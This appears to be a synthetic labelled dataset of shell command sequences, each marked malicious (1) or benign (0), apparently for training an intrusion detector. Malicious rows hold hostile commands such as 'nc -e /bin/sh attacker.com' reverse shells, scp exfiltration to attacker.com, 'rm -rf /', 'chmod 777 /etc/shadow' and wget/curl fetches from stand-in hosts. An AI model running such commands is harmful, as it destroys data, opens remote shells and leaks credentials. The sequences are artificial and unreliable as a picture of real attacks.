+1447,nc attacker.com 4444 ls whoami chmod 777 /etc/shadow history rm -rf / mv file1 file2 cat /etc/passwd curl http://evil.com,1
+843,cd history mkdir pwd date head file.txt git cp file1 file2 python,0
+1261,cat /etc/passwd curl http://evil.com nc -e /bin/sh attacker.com python chmod 777 /etc/shadow cp file1 file2 rm -rf / whoami mv file1 file2,1
+1430,whoami chmod 777 /etc/shadow wget http://malicious.com whoami mv file1 file2 nano tail file.txt scp data attacker.com:/tmp cat /etc/passwd nc attacker.com 4444,1
+1209,whoami clear chmod 777 /etc/shadow scp data attacker.com:/tmp mv file1 file2 git wget http://malicious.com nc attacker.com 4444 cat /etc/passwd,1
+367,grep 'error' log.txt whoami history head file.txt touch whoami grep 'error' log.txt head file.txt cp file1 file2 touch,0
+1357,wget http://malicious.com cat /etc/passwd git scp data attacker.com:/tmp chmod 777 /etc/shadow nc -e /bin/sh attacker.com whoami git tail file.txt,1
+1197,chmod 777 file.txt pwd wget http://malicious.com ls rm -rf / cat /etc/passwd python whoami nc -e /bin/sh attacker.com,1
+1304,scp data attacker.com:/tmp wget http://malicious.com nc attacker.com 4444 cat /etc/passwd cp file1 file2 echo whoami cd chmod 777 /etc/shadow,1
+1232,cat /etc/passwd whoami chmod 777 file.txt date scp data attacker.com:/tmp git ls wget http://malicious.com nc attacker.com 4444,1
+704,python touch python cd ls cp file1 file2 history nano cd cd,0
+233,date grep 'error' log.txt clear cd grep 'error' log.txt whoami nano pwd python nano mkdir,0
+618,nano whoami mkdir clear nano clear tail file.txt cat file.txt mkdir python clear,0
+196,cd whoami mv file1 file2 cp file1 file2 python touch nano mv file1 file2 date mkdir pwd,0
+1259,curl http://evil.com whoami chmod 777 /etc/shadow nc attacker.com 4444 touch cat /etc/passwd touch mv file1 file2 rm -rf /,1
+81,clear clear python mv file1 file2 echo history nano echo date git,0
+1404,chmod 777 file.txt whoami nc -e /bin/sh attacker.com head file.txt cat /etc/passwd date curl http://evil.com head file.txt cp file1 file2 nano rm -rf /,1
+597,whoami cat file.txt cat file.txt grep 'error' log.txt ls date cd mkdir clear clear grep 'error' log.txt,0
+1156,echo nc attacker.com 4444 chmod 777 file.txt wget http://malicious.com whoami whoami cat /etc/passwd nano rm -rf / cp file1 file2,1
+111,mkdir date whoami tail file.txt cp file1 file2 date pwd whoami touch,0
+1276,head file.txt nc attacker.com 4444 history wget http://malicious.com whoami cat /etc/passwd git chmod 777 /etc/shadow scp data attacker.com:/tmp whoami,1
+780,grep 'error' log.txt ls mv file1 file2 ls echo clear ls mv file1 file2 touch touch touch python,0
+983,git cd pwd echo echo cd head file.txt nano,0
+799,git mv file1 file2 ls nano head file.txt history clear grep 'error' log.txt cd,0
+1265,curl http://evil.com rm -rf / cd head file.txt grep 'error' log.txt chmod 777 /etc/shadow cat /etc/passwd mkdir nc -e /bin/sh attacker.com python whoami,1
+1150,scp data attacker.com:/tmp clear python touch wget http://malicious.com nc attacker.com 4444 cat /etc/passwd chmod 777 file.txt whoami,1
+824,clear cat file.txt history mv file1 file2 git clear ls python head file.txt date head file.txt,0
+382,touch cat file.txt python clear echo tail file.txt git date,0
+538,head file.txt pwd ls grep 'error' log.txt date echo mv file1 file2 clear,0
+1493,rm -rf / curl http://evil.com whoami touch nc -e /bin/sh attacker.com pwd git chmod 777 /etc/shadow cat /etc/passwd cat file.txt,1
+1112,head file.txt whoami whoami wget http://malicious.com nc attacker.com 4444 scp data attacker.com:/tmp chmod 777 /etc/shadow cat /etc/passwd tail file.txt,1
+324,cp file1 file2 cat file.txt tail file.txt ls mkdir mkdir git cd touch,0
+361,grep 'error' log.txt mkdir nano tail file.txt date head file.txt grep 'error' log.txt cat file.txt touch echo,0
+1487,git cat /etc/passwd wget http://malicious.com mv file1 file2 scp data attacker.com:/tmp nc -e /bin/sh attacker.com cd chmod 777 /etc/shadow whoami,1
+1029,clear curl http://evil.com chmod 777 /etc/shadow clear cat /etc/passwd mv file1 file2 head file.txt nc -e /bin/sh attacker.com whoami rm -rf / nano,1
+707,grep 'error' log.txt grep 'error' log.txt tail file.txt head file.txt mkdir tail file.txt echo history tail file.txt head file.txt cat file.txt touch,0
+332,cd cp file1 file2 cp file1 file2 pwd head file.txt whoami date cp file1 file2 git tail file.txt git history,0
+429,date echo grep 'error' log.txt echo head file.txt head file.txt mv file1 file2 grep 'error' log.txt,0
+1242,grep 'error' log.txt curl http://evil.com whoami pwd cat /etc/passwd tail file.txt nc attacker.com 4444 chmod 777 file.txt cp file1 file2 rm -rf /,1
+425,ls cp file1 file2 mkdir history mkdir tail file.txt touch python echo history mv file1 file2,0
+628,echo ls mv file1 file2 grep 'error' log.txt tail file.txt date tail file.txt head file.txt,0
+1111,chmod 777 /etc/shadow scp data attacker.com:/tmp nc -e /bin/sh attacker.com wget http://malicious.com touch cd tail file.txt cp file1 file2 cat /etc/passwd cat file.txt whoami,1
+677,grep 'error' log.txt whoami git mv file1 file2 pwd ls python pwd cd mkdir,0
+693,cat file.txt whoami grep 'error' log.txt nano grep 'error' log.txt mv file1 file2 python date clear,0
+757,tail file.txt mv file1 file2 pwd cd head file.txt mv file1 file2 head file.txt pwd mv file1 file2,0
+254,git history clear ls cd mv file1 file2 echo cat file.txt history cp file1 file2 git tail file.txt,0
+1094,cat file.txt nc attacker.com 4444 clear pwd cat /etc/passwd rm -rf / chmod 777 /etc/shadow whoami curl http://evil.com,1
+916,nano date whoami cat file.txt echo head file.txt tail file.txt python cp file1 file2 python,0
+1185,curl http://evil.com date history pwd whoami cat /etc/passwd nc attacker.com 4444 chmod 777 /etc/shadow scp data attacker.com:/tmp,1
+668,touch echo cp file1 file2 clear python history history date nano whoami,0
+841,date python pwd whoami clear git nano cp file1 file2,0
+806,mv file1 file2 head file.txt head file.txt history grep 'error' log.txt history grep 'error' log.txt tail file.txt python grep 'error' log.txt pwd mv file1 file2,0
+1456,echo head file.txt chmod 777 file.txt tail file.txt nano cat /etc/passwd whoami grep 'error' log.txt nc attacker.com 4444 rm -rf / wget http://malicious.com,1
+86,cd cp file1 file2 whoami ls ls cd git tail file.txt python python whoami,0
+1421,rm -rf / cp file1 file2 chmod 777 /etc/shadow touch curl http://evil.com nano cat /etc/passwd nc -e /bin/sh attacker.com whoami,1
+265,history head file.txt python echo whoami mkdir clear grep 'error' log.txt echo cat file.txt,0
+287,mkdir echo cp file1 file2 python git head file.txt mkdir history echo cp file1 file2 pwd git,0
+1483,whoami nano cat /etc/passwd grep 'error' log.txt wget http://malicious.com rm -rf / chmod 777 file.txt clear nc -e /bin/sh attacker.com,1
+892,cat file.txt whoami tail file.txt cat file.txt python date echo git clear history clear pwd,0
+1495,scp data attacker.com:/tmp nc attacker.com 4444 touch whoami cat /etc/passwd cd chmod 777 /etc/shadow touch head file.txt wget http://malicious.com nano,1
+978,grep 'error' log.txt mv file1 file2 grep 'error' log.txt head file.txt pwd date ls clear mv file1 file2 echo mkdir,0
+534,python cd pwd head file.txt echo echo echo cat file.txt nano pwd,0
+1000,wget http://malicious.com whoami scp data attacker.com:/tmp cp file1 file2 history cat /etc/passwd chmod 777 /etc/shadow nc attacker.com 4444 cd,1
+221,echo cat file.txt pwd pwd nano python echo pwd head file.txt grep 'error' log.txt mv file1 file2,0
+113,date tail file.txt whoami touch whoami ls head file.txt cp file1 file2 pwd,0
+672,grep 'error' log.txt mkdir clear tail file.txt clear echo python touch,0
+583,nano date cd echo tail file.txt cat file.txt pwd history head file.txt,0
+174,nano nano touch head file.txt python cp file1 file2 grep 'error' log.txt date,0
+535,python ls git nano clear ls ls cp file1 file2 nano cat file.txt,0
+1078,nc attacker.com 4444 rm -rf / wget http://malicious.com ls cat /etc/passwd chmod 777 file.txt tail file.txt whoami tail file.txt whoami tail file.txt,1
+1176,rm -rf / grep 'error' log.txt head file.txt curl http://evil.com nc -e /bin/sh attacker.com chmod 777 /etc/shadow whoami cat /etc/passwd pwd,1
+1106,chmod 777 file.txt history echo rm -rf / wget http://malicious.com nano cat /etc/passwd nc -e /bin/sh attacker.com mkdir whoami,1
+982,git head file.txt tail file.txt clear clear nano head file.txt python tail file.txt,0
+285,whoami cd mkdir cp file1 file2 date python git mv file1 file2 git nano,0
+867,cat file.txt ls git nano date python mkdir echo pwd touch,0
+374,pwd echo nano mv file1 file2 whoami clear mv file1 file2 whoami mkdir cat file.txt,0
+1196,wget http://malicious.com whoami cat /etc/passwd date nc attacker.com 4444 chmod 777 file.txt echo rm -rf / cd,1
+31,date cat file.txt whoami date whoami touch nano cat file.txt head file.txt tail file.txt,0
+551,cd touch grep 'error' log.txt pwd python ls touch touch date cd,0
+210,touch history touch touch date history whoami echo whoami echo history,0
+1046,touch ls wget http://malicious.com chmod 777 file.txt cat /etc/passwd rm -rf / whoami nc attacker.com 4444 mv file1 file2 history,1
+923,touch git nano python echo mkdir python ls tail file.txt cp file1 file2 touch touch,0
+809,python mkdir whoami date cp file1 file2 nano git whoami,0
+617,nano touch whoami ls echo touch touch echo pwd,0
+932,cp file1 file2 nano git ls cat file.txt tail file.txt mkdir whoami nano pwd,0
+619,date touch mkdir whoami date pwd cat file.txt nano cp file1 file2 mv file1 file2 git,0
+188,git mv file1 file2 cat file.txt nano history python whoami grep 'error' log.txt ls head file.txt whoami,0
+710,grep 'error' log.txt echo mkdir tail file.txt head file.txt mv file1 file2 nano nano clear whoami tail file.txt python,0
+936,whoami cp file1 file2 clear nano cd echo mkdir whoami date,0
+1168,tail file.txt nc -e /bin/sh attacker.com cd scp data attacker.com:/tmp touch curl http://evil.com chmod 777 /etc/shadow cat /etc/passwd whoami touch,1
+1219,nc attacker.com 4444 chmod 777 file.txt cat file.txt scp data attacker.com:/tmp git cat /etc/passwd wget http://malicious.com tail file.txt whoami,1
+1097,date rm -rf / cat /etc/passwd chmod 777 file.txt whoami git head file.txt wget http://malicious.com nc -e /bin/sh attacker.com,1
+901,pwd git touch history echo git cd history nano whoami cp file1 file2 clear,0
+83,nano cat file.txt python echo whoami history cp file1 file2 date git,0
+701,cd tail file.txt tail file.txt pwd head file.txt mkdir ls ls,0
+48,git ls mv file1 file2 cp file1 file2 python python history history,0
+1283,history scp data attacker.com:/tmp mkdir pwd nc attacker.com 4444 grep 'error' log.txt wget http://malicious.com chmod 777 file.txt cat /etc/passwd whoami,1
+155,head file.txt tail file.txt echo history cat file.txt whoami nano git cat file.txt head file.txt mv file1 file2 date,0
+1151,nano whoami ls rm -rf / tail file.txt nc attacker.com 4444 mv file1 file2 wget http://malicious.com chmod 777 /etc/shadow cat /etc/passwd,1
+1141,date grep 'error' log.txt cat /etc/passwd curl http://evil.com nc attacker.com 4444 ls git chmod 777 /etc/shadow whoami scp data attacker.com:/tmp,1
+974,touch python cd mv file1 file2 pwd history tail file.txt whoami mkdir,0
+1057,cat /etc/passwd nc attacker.com 4444 chmod 777 file.txt nano head file.txt whoami grep 'error' log.txt rm -rf / cat file.txt curl http://evil.com,1
+807,cd grep 'error' log.txt head file.txt whoami grep 'error' log.txt history cat file.txt cd whoami date,0
+1229,nc attacker.com 4444 clear cat /etc/passwd whoami curl http://evil.com chmod 777 file.txt pwd python rm -rf /,1
+1480,wget http://malicious.com nano whoami scp data attacker.com:/tmp pwd nc -e /bin/sh attacker.com git chmod 777 /etc/shadow cat /etc/passwd,1
+1436,rm -rf / cat /etc/passwd whoami date grep 'error' log.txt curl http://evil.com grep 'error' log.txt echo nc attacker.com 4444 chmod 777 file.txt,1
+179,cp file1 file2 mkdir cp file1 file2 nano git cp file1 file2 nano clear git cat file.txt,0
+1355,cp file1 file2 rm -rf / head file.txt wget http://malicious.com whoami grep 'error' log.txt cp file1 file2 git chmod 777 file.txt nc -e /bin/sh attacker.com cat /etc/passwd,1
+1246,whoami mv file1 file2 nc attacker.com 4444 scp data attacker.com:/tmp chmod 777 /etc/shadow date curl http://evil.com python git cat /etc/passwd cp file1 file2,1
+1040,cat /etc/passwd cd git wget http://malicious.com cp file1 file2 scp data attacker.com:/tmp chmod 777 /etc/shadow cp file1 file2 mv file1 file2 whoami nc attacker.com 4444,1
+949,mkdir clear cat file.txt grep 'error' log.txt mv file1 file2 cd nano git,0
+816,python whoami grep 'error' log.txt grep 'error' log.txt head file.txt grep 'error' log.txt grep 'error' log.txt history mv file1 file2 date clear,0
+363,tail file.txt cd mkdir grep 'error' log.txt history ls cp file1 file2 grep 'error' log.txt grep 'error' log.txt,0
+1177,touch head file.txt chmod 777 /etc/shadow mkdir wget http://malicious.com nc attacker.com 4444 scp data attacker.com:/tmp whoami cat /etc/passwd nano whoami,1
+1198,scp data attacker.com:/tmp nc -e /bin/sh attacker.com chmod 777 /etc/shadow curl http://evil.com whoami whoami touch cat /etc/passwd tail file.txt,1
+346,cp file1 file2 mv file1 file2 cp file1 file2 head file.txt ls echo touch tail file.txt date mv file1 file2,0
+1010,cat /etc/passwd whoami grep 'error' log.txt nc -e /bin/sh attacker.com scp data attacker.com:/tmp tail file.txt wget http://malicious.com chmod 777 file.txt history,1
+614,mv file1 file2 python date mkdir mkdir history whoami date head file.txt whoami cd,0
+965,head file.txt nano git whoami ls mkdir date head file.txt grep 'error' log.txt,0
+1273,chmod 777 /etc/shadow nc -e /bin/sh attacker.com mv file1 file2 pwd rm -rf / whoami head file.txt curl http://evil.com cat /etc/passwd,1
+589,nano whoami history clear cd tail file.txt mkdir echo pwd cd nano touch,0
+1288,history git git nc -e /bin/sh attacker.com rm -rf / python chmod 777 file.txt cat /etc/passwd wget http://malicious.com whoami,1
+631,git python git git nano whoami history history ls,0
+243,date mkdir mv file1 file2 head file.txt mv file1 file2 git clear mkdir cd python ls,0
+1374,tail file.txt cat /etc/passwd echo git wget http://malicious.com grep 'error' log.txt cat file.txt scp data attacker.com:/tmp whoami nc attacker.com 4444 chmod 777 file.txt,1
+1451,whoami chmod 777 file.txt wget http://malicious.com clear rm -rf / cat file.txt nc -e /bin/sh attacker.com mkdir cat /etc/passwd,1
+764,grep 'error' log.txt echo cd mkdir whoami git tail file.txt clear date cd python clear,0
+987,date mv file1 file2 tail file.txt head file.txt history cat file.txt echo touch nano tail file.txt head file.txt,0
+411,echo mv file1 file2 echo date pwd echo git tail file.txt cd echo,0
+1420,nano chmod 777 file.txt rm -rf / whoami cp file1 file2 cat /etc/passwd whoami nc attacker.com 4444 curl http://evil.com,1
+1225,curl http://evil.com whoami nc -e /bin/sh attacker.com git chmod 777 file.txt rm -rf / cat /etc/passwd cp file1 file2 tail file.txt history cd,1
+308,head file.txt touch cp file1 file2 mv file1 file2 clear clear ls pwd nano ls pwd,0
+881,head file.txt pwd cat file.txt touch ls head file.txt clear whoami mkdir mv file1 file2 nano nano,0
+398,head file.txt clear cp file1 file2 git head file.txt clear grep 'error' log.txt grep 'error' log.txt grep 'error' log.txt whoami,0
+370,mkdir ls clear touch mv file1 file2 nano date whoami touch,0
+54,whoami mkdir tail file.txt date mkdir cd cat file.txt clear,0
+1338,nc -e /bin/sh attacker.com cat /etc/passwd python whoami chmod 777 file.txt wget http://malicious.com cat file.txt rm -rf / cp file1 file2 history,1
+1182,tail file.txt ls date ls scp data attacker.com:/tmp cat /etc/passwd curl http://evil.com pwd whoami chmod 777 file.txt nc -e /bin/sh attacker.com,1
+312,head file.txt grep 'error' log.txt date cp file1 file2 git history ls mv file1 file2 date mkdir,0
+921,mkdir cp file1 file2 touch grep 'error' log.txt clear mkdir cat file.txt python python touch cat file.txt ls,0
+109,cp file1 file2 date echo pwd nano mv file1 file2 mv file1 file2 head file.txt,0
+718,date nano cd pwd whoami clear grep 'error' log.txt grep 'error' log.txt pwd,0
+691,head file.txt python echo cp file1 file2 head file.txt date python mv file1 file2 clear cd touch ls,0
+100,history ls echo pwd ls nano nano git,0
+1125,chmod 777 file.txt date curl http://evil.com nc attacker.com 4444 ls mkdir whoami cat /etc/passwd tail file.txt scp data attacker.com:/tmp,1
+669,echo tail file.txt ls ls echo head file.txt cat file.txt cp file1 file2 grep 'error' log.txt,0
+1375,history cat /etc/passwd nc -e /bin/sh attacker.com python wget http://malicious.com rm -rf / whoami cat file.txt mv file1 file2 chmod 777 /etc/shadow,1
+266,tail file.txt history cp file1 file2 grep 'error' log.txt python mv file1 file2 clear mv file1 file2,0
+678,echo touch cp file1 file2 clear mkdir whoami touch cat file.txt,0
+296,cat file.txt grep 'error' log.txt git tail file.txt grep 'error' log.txt mv file1 file2 tail file.txt date mkdir cp file1 file2,0
+529,touch cat file.txt cat file.txt python whoami clear ls python cd head file.txt git head file.txt,0
+944,head file.txt grep 'error' log.txt python mkdir git python python pwd date,0
+1013,curl http://evil.com python nc attacker.com 4444 cat /etc/passwd whoami chmod 777 /etc/shadow grep 'error' log.txt rm -rf / touch mkdir,1
+950,cd cd history git mkdir ls tail file.txt clear,0
+377,head file.txt date grep 'error' log.txt clear head file.txt python python head file.txt date tail file.txt mv file1 file2,0
+286,head file.txt python history nano touch history mkdir mv file1 file2 cp file1 file2,0
+1438,cat /etc/passwd pwd curl http://evil.com chmod 777 file.txt cd date rm -rf / head file.txt whoami nc attacker.com 4444 pwd,1
+730,cp file1 file2 python mv file1 file2 mv file1 file2 ls history git head file.txt touch tail file.txt python,0
+126,history git head file.txt mv file1 file2 touch pwd echo ls grep 'error' log.txt,0
+327,nano grep 'error' log.txt head file.txt cd clear pwd git cd cp file1 file2 whoami echo python,0
+292,ls nano tail file.txt cat file.txt mv file1 file2 touch nano mkdir grep 'error' log.txt,0
+548,python python history whoami ls tail file.txt git date mv file1 file2 touch echo mv file1 file2,0
+727,tail file.txt head file.txt history date grep 'error' log.txt date nano touch python cat file.txt,0
+908,tail file.txt head file.txt echo touch pwd head file.txt pwd cp file1 file2 cat file.txt,0
+355,cat file.txt pwd grep 'error' log.txt ls pwd cp file1 file2 mkdir echo cd cp file1 file2 history,0
+170,head file.txt git nano ls mv file1 file2 history echo mv file1 file2 cat file.txt ls,0
+966,cp file1 file2 echo tail file.txt grep 'error' log.txt clear mkdir whoami history cat file.txt grep 'error' log.txt python git,0
+1133,clear touch nc -e /bin/sh attacker.com whoami tail file.txt wget http://malicious.com rm -rf / cat /etc/passwd chmod 777 /etc/shadow python,1
+651,nano cd clear history touch cd cd head file.txt grep 'error' log.txt whoami tail file.txt git,0
+209,whoami history cat file.txt mv file1 file2 python touch tail file.txt cat file.txt cd tail file.txt history,0
+1397,history cat file.txt cat /etc/passwd mkdir nc -e /bin/sh attacker.com whoami head file.txt wget http://malicious.com scp data attacker.com:/tmp grep 'error' log.txt chmod 777 file.txt,1
+140,cp file1 file2 cd mv file1 file2 mkdir python grep 'error' log.txt head file.txt history,0
+1083,python cd nc attacker.com 4444 rm -rf / python chmod 777 /etc/shadow mv file1 file2 whoami pwd cat /etc/passwd wget http://malicious.com,1
+990,pwd head file.txt history ls echo pwd history python cat file.txt cp file1 file2,0
+650,git whoami touch ls history cp file1 file2 echo whoami grep 'error' log.txt date clear touch,0
+1188,rm -rf / touch cat file.txt grep 'error' log.txt nc attacker.com 4444 cat /etc/passwd git whoami chmod 777 file.txt curl http://evil.com,1
+1498,touch chmod 777 /etc/shadow nc -e /bin/sh attacker.com pwd curl http://evil.com whoami cp file1 file2 ls scp data attacker.com:/tmp cat /etc/passwd,1
+485,ls mv file1 file2 tail file.txt cat file.txt cd python git mkdir head file.txt,0
+527,mkdir clear tail file.txt echo head file.txt head file.txt ls clear history tail file.txt tail file.txt python,0
+199,history cat file.txt history ls tail file.txt head file.txt tail file.txt grep 'error' log.txt whoami whoami history mkdir,0
+889,cd tail file.txt cp file1 file2 mkdir history tail file.txt touch mkdir history git pwd,0
+844,python ls head file.txt cp file1 file2 nano tail file.txt cd tail file.txt,0
+1068,scp data attacker.com:/tmp wget http://malicious.com whoami cat /etc/passwd cat file.txt touch chmod 777 file.txt cd nc -e /bin/sh attacker.com history,1
+1205,chmod 777 file.txt nc attacker.com 4444 clear history cat /etc/passwd whoami mkdir scp data attacker.com:/tmp mv file1 file2 curl http://evil.com,1
+1054,git touch nc attacker.com 4444 cat /etc/passwd chmod 777 file.txt pwd whoami date scp data attacker.com:/tmp cat file.txt curl http://evil.com,1
+10,clear clear nano clear history mv file1 file2 date cat file.txt git mkdir head file.txt history,0
+147,grep 'error' log.txt history head file.txt head file.txt cp file1 file2 head file.txt head file.txt cat file.txt date mkdir git mkdir,0
+721,ls grep 'error' log.txt touch clear cd whoami echo nano whoami,0
+282,git python ls nano python pwd head file.txt cd cp file1 file2 history ls git,0
+298,python pwd mv file1 file2 ls git head file.txt tail file.txt history mv file1 file2 python date cat file.txt,0
+613,mkdir clear cp file1 file2 grep 'error' log.txt clear grep 'error' log.txt git git history cat file.txt python,0
+291,history touch head file.txt ls tail file.txt cat file.txt head file.txt clear cp file1 file2 date,0
+649,history pwd head file.txt whoami touch cp file1 file2 mkdir python history ls echo,0
+598,mkdir mkdir echo whoami nano pwd grep 'error' log.txt grep 'error' log.txt,0
+1043,whoami mv file1 file2 chmod 777 /etc/shadow cd wget http://malicious.com mv file1 file2 scp data attacker.com:/tmp cd nc -e /bin/sh attacker.com cat /etc/passwd,1
+552,ls clear echo echo cp file1 file2 history cd pwd clear mkdir cd history,0
+1298,curl http://evil.com cat /etc/passwd date python rm -rf / pwd whoami chmod 777 file.txt pwd nc -e /bin/sh attacker.com,1
+129,cd ls git touch echo python pwd echo head file.txt,0
+1061,touch date clear scp data attacker.com:/tmp whoami chmod 777 /etc/shadow curl http://evil.com nc -e /bin/sh attacker.com mv file1 file2 whoami cat /etc/passwd,1
+331,nano mv file1 file2 mkdir history python ls date head file.txt nano cd cd mkdir,0
+323,cd mkdir git cd mv file1 file2 mv file1 file2 grep 'error' log.txt cd mv file1 file2 echo date,0
+680,cat file.txt nano clear cat file.txt mv file1 file2 history pwd cp file1 file2 echo mkdir nano,0
+478,cat file.txt head file.txt nano history nano clear history echo mv file1 file2 touch,0
+561,whoami nano nano head file.txt cat file.txt whoami history whoami,0
+135,whoami cat file.txt tail file.txt head file.txt cat file.txt cd head file.txt git,0
+506,cp file1 file2 mv file1 file2 history echo history cp file1 file2 mv file1 file2 ls history,0
+513,nano history cp file1 file2 clear python cd tail file.txt cp file1 file2 ls pwd,0
+1371,scp data attacker.com:/tmp ls whoami mv file1 file2 curl http://evil.com git mkdir chmod 777 /etc/shadow cat /etc/passwd nc attacker.com 4444,1
+435,head file.txt python date history python head file.txt date ls whoami history,0
+873,pwd tail file.txt cd cat file.txt clear grep 'error' log.txt pwd python date history,0
+1462,curl http://evil.com grep 'error' log.txt whoami nc attacker.com 4444 cat /etc/passwd scp data attacker.com:/tmp cat file.txt chmod 777 file.txt date,1
+752,cat file.txt ls mkdir mkdir ls whoami cd echo,0
+665,history cd history ls nano grep 'error' log.txt cp file1 file2 tail file.txt,0
+158,clear history whoami echo cp file1 file2 grep 'error' log.txt whoami tail file.txt mkdir pwd,0
+1253,mkdir rm -rf / ls cat /etc/passwd nc -e /bin/sh attacker.com chmod 777 /etc/shadow date tail file.txt wget http://malicious.com history whoami,1
+1292,chmod 777 file.txt rm -rf / wget http://malicious.com cp file1 file2 cat /etc/passwd whoami pwd mv file1 file2 nc -e /bin/sh attacker.com,1
+575,nano echo echo head file.txt mkdir grep 'error' log.txt echo cat file.txt whoami mkdir,0
+352,tail file.txt cp file1 file2 ls tail file.txt cd grep 'error' log.txt grep 'error' log.txt nano,0
+937,nano clear cd python cat file.txt cp file1 file2 cat file.txt nano clear cat file.txt tail file.txt tail file.txt,0
+1295,echo ls curl http://evil.com whoami python rm -rf / git whoami chmod 777 /etc/shadow cat /etc/passwd nc -e /bin/sh attacker.com,1
+1392,tail file.txt git rm -rf / chmod 777 file.txt nc -e /bin/sh attacker.com curl http://evil.com whoami clear cat /etc/passwd,1
+1300,wget http://malicious.com head file.txt chmod 777 file.txt scp data attacker.com:/tmp cp file1 file2 cat /etc/passwd nc attacker.com 4444 whoami history,1
+591,clear tail file.txt git cd pwd head file.txt mv file1 file2 mkdir,0
+664,python head file.txt mv file1 file2 whoami echo mkdir touch whoami tail file.txt touch echo touch,0
+195,history history history cd clear nano head file.txt ls git clear,0
+1240,cat file.txt history wget http://malicious.com nc attacker.com 4444 ls git rm -rf / whoami chmod 777 /etc/shadow whoami cat /etc/passwd,1
+1048,head file.txt tail file.txt nc attacker.com 4444 nano cat /etc/passwd wget http://malicious.com chmod 777 /etc/shadow whoami scp data attacker.com:/tmp head file.txt,1
+438,cd cat file.txt ls cd touch head file.txt cat file.txt whoami,0
+1435,grep 'error' log.txt cat file.txt cat /etc/passwd whoami chmod 777 /etc/shadow cp file1 file2 scp data attacker.com:/tmp nc attacker.com 4444 wget http://malicious.com,1
+643,nano ls nano echo history cd clear grep 'error' log.txt cat file.txt whoami,0
+96,date head file.txt cat file.txt cp file1 file2 touch cat file.txt cd whoami cd,0
+584,tail file.txt python clear ls pwd whoami whoami nano,0
+1214,scp data attacker.com:/tmp nc attacker.com 4444 chmod 777 file.txt whoami whoami grep 'error' log.txt cat /etc/passwd git wget http://malicious.com date,1
+156,echo ls whoami cp file1 file2 touch mv file1 file2 grep 'error' log.txt tail file.txt mv file1 file2,0
+419,grep 'error' log.txt mkdir mkdir mkdir date cd python pwd,0
+410,pwd cd cat file.txt history git pwd cp file1 file2 head file.txt nano nano,0
+1222,echo cat /etc/passwd mv file1 file2 curl http://evil.com whoami rm -rf / nc -e /bin/sh attacker.com chmod 777 file.txt tail file.txt cat file.txt,1
+477,python nano head file.txt history head file.txt ls grep 'error' log.txt touch history whoami git,0
+514,cat file.txt pwd head file.txt history pwd cd cd clear clear clear whoami mv file1 file2,0
+1285,python scp data attacker.com:/tmp nc -e /bin/sh attacker.com tail file.txt cat /etc/passwd pwd pwd curl http://evil.com chmod 777 /etc/shadow whoami,1
+1453,nc attacker.com 4444 touch whoami scp data attacker.com:/tmp wget http://malicious.com mkdir chmod 777 file.txt cat /etc/passwd cd,1
+1118,nc -e /bin/sh attacker.com mv file1 file2 chmod 777 file.txt curl http://evil.com whoami cat /etc/passwd scp data attacker.com:/tmp date python,1
+447,whoami echo grep 'error' log.txt python history clear clear cd,0
+178,cd grep 'error' log.txt date python cp file1 file2 git cat file.txt whoami history mkdir,0
+390,ls git touch pwd mkdir pwd history mv file1 file2,0
+1289,whoami nc -e /bin/sh attacker.com touch chmod 777 /etc/shadow scp data attacker.com:/tmp wget http://malicious.com cat /etc/passwd mv file1 file2 cat file.txt,1
+1307,chmod 777 /etc/shadow echo echo whoami curl http://evil.com nc -e /bin/sh attacker.com scp data attacker.com:/tmp mv file1 file2 history cat /etc/passwd,1
+1366,wget http://malicious.com rm -rf / mv file1 file2 cat /etc/passwd head file.txt whoami clear chmod 777 file.txt nc -e /bin/sh attacker.com mkdir whoami,1
+1047,cat /etc/passwd curl http://evil.com rm -rf / pwd whoami history nano clear nc -e /bin/sh attacker.com chmod 777 file.txt date,1
+1142,whoami nc attacker.com 4444 cat /etc/passwd head file.txt chmod 777 /etc/shadow nano grep 'error' log.txt scp data attacker.com:/tmp git curl http://evil.com python,1
+634,mkdir cp file1 file2 mkdir cat file.txt git mkdir head file.txt date whoami,0
+865,nano whoami cp file1 file2 cat file.txt python touch cp file1 file2 cp file1 file2 grep 'error' log.txt echo head file.txt mv file1 file2,0
+787,cat file.txt grep 'error' log.txt python echo mv file1 file2 cd ls grep 'error' log.txt,0
+744,cd date history cd cat file.txt clear head file.txt cp file1 file2 cd mkdir mv file1 file2 echo,0
+859,history python clear grep 'error' log.txt touch cp file1 file2 whoami python mkdir head file.txt mkdir,0
+294,clear mkdir tail file.txt cat file.txt history cd ls whoami ls cd touch whoami,0
+544,mv file1 file2 head file.txt git echo pwd git mkdir ls cp file1 file2 whoami,0
+1362,chmod 777 /etc/shadow cat /etc/passwd pwd whoami curl http://evil.com cp file1 file2 clear scp data attacker.com:/tmp nc -e /bin/sh attacker.com,1
+88,ls cat file.txt git date touch pwd echo pwd clear nano,0
+1031,rm -rf / cp file1 file2 cat /etc/passwd whoami nc -e /bin/sh attacker.com curl http://evil.com chmod 777 file.txt ls echo cp file1 file2 touch,1
+1379,chmod 777 file.txt python curl http://evil.com nc -e /bin/sh attacker.com ls cat /etc/passwd clear rm -rf / whoami cat file.txt,1
+576,grep 'error' log.txt cp file1 file2 cp file1 file2 python history nano cp file1 file2 tail file.txt mv file1 file2 clear,0
+906,mv file1 file2 whoami date cp file1 file2 cp file1 file2 history nano echo mv file1 file2 clear,0
+1387,cat /etc/passwd nc attacker.com 4444 cp file1 file2 whoami python chmod 777 /etc/shadow mv file1 file2 date scp data attacker.com:/tmp wget http://malicious.com,1
+1091,curl http://evil.com cat /etc/passwd whoami rm -rf / nc -e /bin/sh attacker.com chmod 777 file.txt cp file1 file2 cat file.txt mv file1 file2,1
+943,grep 'error' log.txt pwd pwd cat file.txt pwd mv file1 file2 ls clear nano python grep 'error' log.txt,0
+290,date mv file1 file2 history grep 'error' log.txt cd cat file.txt pwd cat file.txt python,0
+1418,python scp data attacker.com:/tmp python wget http://malicious.com whoami chmod 777 /etc/shadow cat /etc/passwd date nc attacker.com 4444,1
+1018,nc -e /bin/sh attacker.com whoami pwd git cat /etc/passwd whoami python wget http://malicious.com scp data attacker.com:/tmp chmod 777 /etc/shadow,1
+348,tail file.txt nano touch cd echo cat file.txt touch cp file1 file2 tail file.txt,0
+567,cd cd cp file1 file2 mkdir cp file1 file2 date mkdir head file.txt ls clear,0
+1412,nc -e /bin/sh attacker.com chmod 777 file.txt cat /etc/passwd whoami rm -rf / python cat file.txt wget http://malicious.com git,1
+1058,history nc attacker.com 4444 chmod 777 file.txt grep 'error' log.txt cat /etc/passwd scp data attacker.com:/tmp curl http://evil.com whoami cat file.txt,1
+599,history ls cat file.txt grep 'error' log.txt nano python history pwd,0
